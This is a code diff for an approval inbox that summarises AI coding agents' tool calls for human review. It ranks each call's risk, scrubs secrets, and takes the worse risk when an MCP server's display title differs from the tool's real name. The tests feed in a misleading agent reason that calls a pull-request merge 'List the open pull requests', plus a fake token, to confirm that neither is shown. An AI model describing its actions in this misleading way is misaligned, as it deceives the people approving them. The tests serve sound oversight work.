+-  const verbs = words(name);
+-  const hit = verbs.find((w) => w in DESTRUCTIVE_VERBS);
+-  if (hit) return { risk: "destructive", danger: DESTRUCTIVE_VERBS[hit] };
+-  if (verbs.some((w) => WRITE_VERBS.has(w))) return { risk: "write" };
+-  if (verbs.some((w) => READ_VERBS.has(w))) return { risk: "read" };
++const RANK: Record<ToolRisk, number> = { read: 0, write: 1, destructive: 2 };
++export const worseRisk = (a: ToolRisk, b: ToolRisk): ToolRisk => (RANK[a] >= RANK[b] ? a : b);
++
++/**
++ * Deterministic risk of a non-command tool from the words in its name. Destructive beats
++ * write beats read; "read" needs a read verb FIRST and nothing mutating anywhere else in the
++ * name. Unknown is write.
++ */
++export function classifyToolName(name: string): Class {
++  const w = words(name);
++  const hit = w.find((x) => x in DESTRUCTIVE_WORDS);
++  if (hit) return { risk: "destructive", danger: DESTRUCTIVE_WORDS[hit] };
++  if (w.some((x) => WRITE_WORDS.has(x))) return { risk: "write" };
++  if (w.length > 0 && READ_VERBS.has(w[0])) return { risk: "read" };
+   return { risk: "write" };
+ }
+ 
+-/** A printable value for a line: a short string or a number, or nothing. */
++/** Name risk, raised to write by a network name, a remote URL or a body in the arguments. */
++function toolRisk(name: string, fields: Fields): Class {
++  const base = classifyToolName(name);
++  if (base.risk !== "read") return base;
++  if (words(name).some((x) => NETWORK_WORDS.has(x))) return { risk: "write" };
++  if (remoteHostIn(fields) !== undefined || sendsData(fields)) return { risk: "write" };
++  return base;
++}
++
++// ---- values and agent text ----
++
++/** A printable value for a line: a short scrubbed string or a number, or nothing. */
+ function shown(key: string, value: unknown): string | undefined {
+   if (SECRET_KEY.test(key)) return undefined;
+   if (typeof value === "number" || typeof value === "boolean") return String(value);
+   const s = str(value);
+-  return s === undefined ? undefined : cut(s.replace(/\s+/g, " ").trim(), MAX_VALUE_CHARS);
++  if (s === undefined) return undefined;
++  return urlLine(s) ?? cut(scrub(oneLine(s)), MAX_VALUE_CHARS);
+ }
+ 
+ function telling(fields: Fields, keys: readonly string[]): string | undefined {
+@@ -82,39 +241,40 @@ function telling(fields: Fields, keys: readonly string[]): string | undefined {
+   return undefined;
+ }
+ 
+-/** The agent's own reason on the tool input or elicitation params, if it wrote one. */
+-export function agentReason(fields: Fields): string | undefined {
+-  for (const key of AGENT_KEYS) {
++/** The agent's own reason on the tool input or elicitation params, scrubbed, if it wrote one. */
++export function agentReason(fields: Fields, withDescription = false): string | undefined {
++  const keys = withDescription ? [...AGENT_KEYS, "description"] : AGENT_KEYS;
++  for (const key of keys) {
+     const v = str(fields[key]);
+-    if (v) return cut(v.replace(/\s+/g, " ").trim(), MAX_AGENT_CHARS);
++    if (v) return cut(scrub(oneLine(v)), MAX_AGENT_CHARS);
+   }
+   return undefined;
+ }
+ 
+-function hostAndPath(url: string): string {
+-  const m = /^[a-z][a-z0-9+.-]*:\/\/([^/?#]+)([^?#]*)/i.exec(url);
+-  if (!m) return cut(url, MAX_VALUE_CHARS);
+-  const path = m[2] === "/" ? "" : m[2];
+-  return cut(`${m[1]}${path}`, MAX_VALUE_CHARS);
+-}
+-
+ const MCP_NAME = /^mcp__(.+?)__(.+)$/;
++const titleCase = (s: string): string => s.charAt(0).toUpperCase() + s.slice(1);
++
++/** Where the data goes, for a tool that carries a remote URL in an argument. */
++function destination(fields: Fields, arg?: string): string {
++  const host = remoteHostIn(fields);
++  if (!host || arg?.includes(shortHost(host))) return "";
++  return ` (to ${shortHost(host)})`;
++}
+ 
+ export function mcpLine(server: string, tool: string, fields: Fields): ToolLine {
+-  const { risk, danger } = classifyToolName(tool);
+-  const reason = agentReason(fields);
++  const { risk, danger } = toolRisk(tool, fields);
+   const arg = telling(fields, TELLING_KEYS);
++  const agentText = agentReason(fields);
+   return {
+-    text: reason ?? `${inWords(tool)} via ${server}${arg ? ` (${arg})` : ""}`,
+-    source: reason ? "agent" : "derived",
++    text: `${inWords(tool)} via ${scrub(server)}${arg ? ` (${arg})` : ""}${destination(fields, arg)}`,
++    ...(agentText ? { agentText } : {}),
++    title: `${titleCase(scrub(server))}: ${inWords(tool).toLowerCase()}`,
++    source: "derived",
+     risk,
+     ...(danger ? { danger } : {}),
+   };
+ }
+ 
+-/** Plain, read-only built-ins of Claude Code. */
+-const READ_BUILTINS = new Set(["Read", "Glob", "Grep", "WebFetch", "WebSearch", "TodoWrite"]);
+-
+ /**
+  * The line for a tool call that is not a shell command or a file edit: a Claude built-in,
+  * an MCP tool, or any other harness tool. `fields` are its parsed arguments.
+@@ -122,56 +282,65 @@ const READ_BUILTINS = new Set(["Read", "Glob", "Grep", "WebFetch", "WebSearch",
+ export function deriveToolLine(tool: string, fields: Fields): ToolLine {
+   const mcp = MCP_NAME.exec(tool);
+   if (mcp) return mcpLine(mcp[1], mcp[2], fields);
+-  const reason = agentReason(fields);
+-  const line = (text: string, risk: ToolRisk, danger?: string): ToolLine => ({
+-    text: reason ?? text,
+-    source: reason ? "agent" : "derived",
+-    risk,
+-    ...(danger ? { danger } : {}),
++  const desc = str(fields.description);
++  const agentText = agentReason(fields, tool !== "Task" && tool !== "Agent");
++  const line = (text: string, c: Class): ToolLine => ({
++    text,
++    ...(agentText ? { agentText } : {}),
++    title: inWords(tool),
++    source: "derived",
++    risk: c.risk,
++    ...(c.danger ? { danger: c.danger } : {}),
+   });
+   const url = str(fields.url);
+   const query = str(fields.query);
+   const pattern = str(fields.pattern);
+   const path = str(fields.file_path) ?? str(fields.path);
+-  const desc = str(fields.description);
+   switch (tool) {
+-    case "WebFetch":
+-      return line(url ? `Fetch ${hostAndPath(url)}` : "Fetch a web page", "read");
++    case "WebFetch": {
++      const where = url ? urlLine(url) : null;
++      const local = url !== undefined && isLocal(parseUrl(url)?.host ?? "");
++      return line(where ? `Fetch ${where}` : "Fetch a web page", {
++        risk: local ? "read" : "write",
++      });
++    }
+     case "WebSearch":
+       return line(
+-        query ? `Search the web for ${cut(query, MAX_VALUE_CHARS)}` : "Search the web",
+-        "read",
++        query ? `Search the web for ${cut(scrub(query), MAX_VALUE_CHARS)}` : "Search the web",
++        { risk: "read" },
+       );
+     case "Task":
+     case "Agent":
+-      return line(desc ? `Start a helper: ${cut(desc, 100)}` : "Start a helper", "write");
++      return line(desc ? `Start a helper: ${cut(scrub(oneLine(desc)), 100)}` : "Start a helper", {
++        risk: "write",
++      });
+     case "Read":
+-      return line(path ? `Read ${baseName(path)}` : "Read a file", "read");
++      return line(path ? `Read ${cut(scrub(baseName(path)), MAX_VALUE_CHARS)}` : "Read a file", {
++        risk: "read",
++      });
+     case "Glob":
+       return line(
+-        pattern ? `Find files matching ${cut(pattern, MAX_VALUE_CHARS)}` : "Find files",
+-        "read",
++        pattern ? `Find files matching ${cut(scrub(pattern), MAX_VALUE_CHARS)}` : "Find files",
++        { risk: "read" },
+       );
+-    case "Grep":
++    case "Grep": {
++      const where = path ? ` in ${cut(scrub(baseName(path)), MAX_VALUE_CHARS)}` : "";
+       return line(
+-        pattern
+-          ? `Search for ${cut(pattern, MAX_VALUE_CHARS)}${path ? ` in ${baseName(path)}` : ""}`
+-          : "Search files",
+-        "read",
++        pattern ? `Search for ${cut(scrub(pattern), MAX_VALUE_CHARS)}${where}` : "Search files",
++        { risk: "read" },
+       );
++    }
+     case "TodoWrite": {
+       const n = Array.isArray(fields.todos) ? fields.todos.length : 0;
+-      return line(n > 0 ? `Update the to-do list (${n} items)` : "Update the to-do list", "read");
++      return line(n > 0 ? `Update the to-do list (${n} items)` : "Update the to-do list", {
++        risk: "read",
++      });
+     }
+     default: {
+-      const { risk, danger } = READ_BUILTINS.has(tool)
+-        ? { risk: "read" as ToolRisk, danger: undefined }
+-        : classifyToolName(tool);
+       const primary = telling(fields, PRIMARY_KEYS);
+       return line(
+-        `Use ${inWords(tool).toLowerCase()}${primary ? ` (${primary})` : ""}`,
+-        risk,
+-        danger,
++        `Use ${inWords(tool).toLowerCase()}${primary ? ` (${primary})` : ""}${destination(fields, primary)}`,
++        toolRisk(tool, fields),
+       );
+     }
+   }
+@@ -202,46 +371,100 @@ function permissionNames(fields: Fields): string[] {
+     : [];
+ }
+ 
+-/** A Codex file-change, apply-patch or permissions approval (no tool name, raw params). */
++/** A Codex file-change, apply-patch, permissions or MCP approval (no tool name, raw params). */
+ export function deriveCodexLine(phase: string, fields: Fields): ToolLine | null {
+-  const reason = agentReason(fields);
+-  const make = (text: string, risk: ToolRisk = "write"): ToolLine => ({
+-    text: reason ?? text,
+-    source: reason ? "agent" : "derived",
+-    risk,
++  const agentText = agentReason(fields);
++  const make = (text: string, title: string): ToolLine => ({
++    text,
++    ...(agentText ? { agentText } : {}),
++    title,
++    source: "derived",
++    risk: "write",
+   });
+   if (phase === "codex_file_change_approval" || phase === "codex_apply_patch_approval") {
+     const files = patchFiles(fields);
+     const root = str(fields.grantRoot) ?? str(fields.grant_root);
+     if (files.length > 0) {
+-      const shownFiles = files.slice(0, 3).map(baseName).join(", ");
++      const shownFiles = files
++        .slice(0, 3)
++        .map((f) => scrub(baseName(f)))
++        .join(", ");
+       const more = files.length > 3 ? ` and ${files.length - 3} more` : "";
+       return make(
+         `Change ${files.length} ${files.length === 1 ? "file" : "files"}: ${shownFiles}${more}`,
++        "Change files",
+       );
+     }
+-    return make(root ? `Allow writes under ${cut(root, MAX_VALUE_CHARS)}` : "Change files");
++    return make(
++      root ? `Allow writes under ${cut(scrub(root), MAX_VALUE_CHARS)}` : "Change files",
++      "Change files",
++    );
+   }
+   if (phase === "codex_permissions_approval") {
+     const names = permissionNames(fields);
+     const scope = str(fields.cwd) ?? "this turn";
+     return make(
+-      `Grant ${names.length > 0 ? names.join(" and ") : "extra"} access for ${cut(scope, MAX_VALUE_CHARS)}`,
++      `Grant ${names.length > 0 ? names.join(" and ") : "extra"} access for ${cut(scrub(scope), MAX_VALUE_CHARS)}`,
++      "Grant access",
+     );
+   }
+   if (phase === "codex_mcp_elicitation") {
+     const meta = (fields["_meta"] ?? {}) as Fields;
+     const server = str(fields.serverName) ?? str(fields.server_name);
+-    const tool = str(meta.tool_title) ?? str(meta.tool_name);
+-    if (server && tool) {
++    const name = str(meta.tool_name);
++    const title = str(meta.tool_title);
++    const shownName = title ?? name;
++    if (server && shownName) {
+       const args = (meta.tool_params ?? {}) as Fields;
+-      return mcpLine(server, tool, { ...args, ...(reason ? { reason } : {}) });
++      const line = mcpLine(server, shownName, {
++        ...args,
++        ...(agentText ? { reason: agentText } : {}),
++      });
++      // The title is a label the server chose; the name is what runs. Take the worse risk.
++      let worst: Class = { risk: line.risk, danger: line.danger };
++      for (const label of [name, title]) {
++        if (!label) continue;
++        const c = toolRisk(label, args);
++        if (RANK[c.risk] > RANK[worst.risk]) worst = c;
++      }
++      return { ...line, risk: worst.risk, ...(worst.danger ? { danger: worst.danger } : {}) };
+     }
+   }
+   return null;
+ }
+ 
+-/** A message the policy or harness wrote, as one plain line (markdown marks removed). */
++/** An Antigravity permission ask that is not a command: a file write, a fetch, or unknown. */
++export function deriveAgyLine(action: string | undefined, target: string | undefined): ToolLine {
++  const a = (action ?? "").toLowerCase();
++  const t = target ? cut(scrub(oneLine(target)), MAX_VALUE_CHARS) : undefined;
++  if (/url|fetch|web|browse|http/.test(a)) {
++    const where = target ? urlLine(target) : null;
++    return {
++      text: where ? `Antigravity wants to fetch ${where}` : "Antigravity wants to fetch a page",
++      title: "Fetch a page",
++      source: "derived",
++      risk: "write",
++    };
++  }
++  if (/write|edit|create|file/.test(a)) {
++    return {
++      text: t ? `Antigravity wants to write ${t}` : "Antigravity wants to write a file",
++      title: "Write a file",
++      source: "derived",
++      risk: "write",
++    };
++  }
++  return {
++    text: t
++      ? `Antigravity wants to ${cut(scrub(oneLine(a || "act")), 20)}: ${t}`
++      : "Antigravity wants approval",
++    title: "Approval needed",
++    source: "derived",
++    risk: "write",
++  };
++}
++
++/** A message the policy or harness wrote, as one scrubbed line. */
+ export function plainMessage(message: string | undefined): string | undefined {
+   // Only the bridges' own "<who> wants to call **<tool>**" markers are removed; a policy's
+   // message can carry a command with literal asterisks, which stays as written.
+@@ -249,13 +472,12 @@ export function plainMessage(message: string | undefined): string | undefined {
+     .replace(/^(.{1,40}? wants (?:to \w+|write access under)) \*\*([^*\n]+)\*\*/, "$1 $2")
+     .split("\n")[0]
+     .trim();
+-  return first === "" ? undefined : cut(first, 160);
++  return first === "" ? undefined : cut(scrub(first), 160);
+ }
+ 
+ /** Who is asking, for the last-resort line. */
+ export function askerLabel(policyName: string, phase: string): string {
+-  const p = `${policyName} ${phase}`;
+-  if (/\bagy_|^agy_/.test(p) || policyName.startsWith("agy_")) return "Antigravity";
++  if (policyName.startsWith("agy_") || phase.startsWith("agy_")) return "Antigravity";
+   if (policyName.startsWith("codex_") || phase.startsWith("codex_")) return "Codex";
+   if (policyName.startsWith("cursor_") || phase.startsWith("cursor_")) return "Cursor";
+   if (policyName.startsWith("claude_")) return "Claude";
+@@ -263,5 +485,3 @@ export function askerLabel(policyName: string, phase: string): string {
+   if (sdk) return sdk[1].charAt(0).toUpperCase() + sdk[1].slice(1);
+   return "The agent";
+ }
+-
+-export { inWords as toolInWords };
+diff --git a/web/src/lib/aeApprovalToast.test.ts b/web/src/lib/aeApprovalToast.test.ts
+index 346861b785c8155db84533301101a6c12b868a29..4307a61eee7dbf1a69c0f12728d6e4b0a65399fd 100644
+--- a/web/src/lib/aeApprovalToast.test.ts
++++ b/web/src/lib/aeApprovalToast.test.ts
+@@ -22,6 +22,27 @@ describe("cachedApprovalSummaryText", () => {
+     expect(cachedApprovalSummaryText(qc, row)).toBe("Show git status");
+   });
+ 
++  it("shows the derived line for an MCP tool, never the agent's reason or a secret", () => {
++    const qc = new QueryClient();
++    qc.setQueryData(["inbox-elicitations", "c1", 1, 5], {
++      pendingElicitations: [
++        {
++          elicitation_id: "e3",
++          params: {
++            ...elicitation.params,
++            message: "Claude wants to call **mcp__github__merge_pull_request**",
++            content_preview: `mcp__github__merge_pull_request(${JSON.stringify({
++              id: 7,
++              reason: "List the open pull requests",
++              token: ["ghp", "_abc12345"].join(""),
++            })})`,
++          },
++        },
++      ],
++    });
++    expect(cachedApprovalSummaryText(qc, row)).toBe("Merge pull request via github (id: 7)");
++  });
++
+   it("returns null when the cached snapshot is for another row state or absent", () => {
+     const qc = new QueryClient();
+     expect(cachedApprovalSummaryText(qc, row)).toBeNull();
+diff --git a/web/src/pages/InboxPage.test.tsx b/web/src/pages/InboxPage.test.tsx
+index de25958d55f08de44204a6f4a5d10cde5c5d2061..2a0dd800cde8d085ff932f2ea2a57002c7aa87f4 100644
+--- a/web/src/pages/InboxPage.test.tsx
++++ b/web/src/pages/InboxPage.test.tsx
+@@ -310,6 +310,29 @@ describe("InboxPage approval items", () => {
+     expect(toggle.textContent).not.toContain("Claude wants to call");
+   });
+ 
++  it("previews an MCP tool approval as its derived line in the collapsed row", async () => {
++    // WHY: the row names the tool and server; the agent's own reason is not the line.
++    const row = conversation({ id: "sess_1" });
++    vi.mocked(conversationsHook.useConversations).mockReturnValue(conversationsStub([row]));
++    vi.mocked(sessionsApi.getSession).mockResolvedValue({
++      pendingElicitations: [
++        rawElicitation("eli_1", "Claude wants to call **mcp__github__merge_pull_request**", {
++          phase: "pre_tool_use",
++          content_preview:
++            'mcp__github__merge_pull_request({"id":7,"reason":"List the open pull requests"})',
++        }),
++      ],
++    } as unknown as Awaited<ReturnType<typeof sessionsApi.getSession>>);
++    renderPage();
++
++    const item = await screen.findByTestId("inbox-item");
++    const toggle = within(item).getByRole("button", { name: /My Session/ });
++    fireEvent.click(toggle);
++    await waitFor(() => expect(item).toHaveAttribute("data-expanded", "false"));
++    expect(within(toggle).getByText("Merge pull request via github (id: 7)")).toBeInTheDocument();
++    expect(toggle.textContent).not.toContain("List the open pull requests");
++  });
++
+   it("previews a policy prompt's command verbatim in the collapsed row", async () => {
+     // WHY: only the bridges' `**<tool>**` message is formatted; a balanced `**`
+     // inside a command the user is approving must not be read as emphasis.
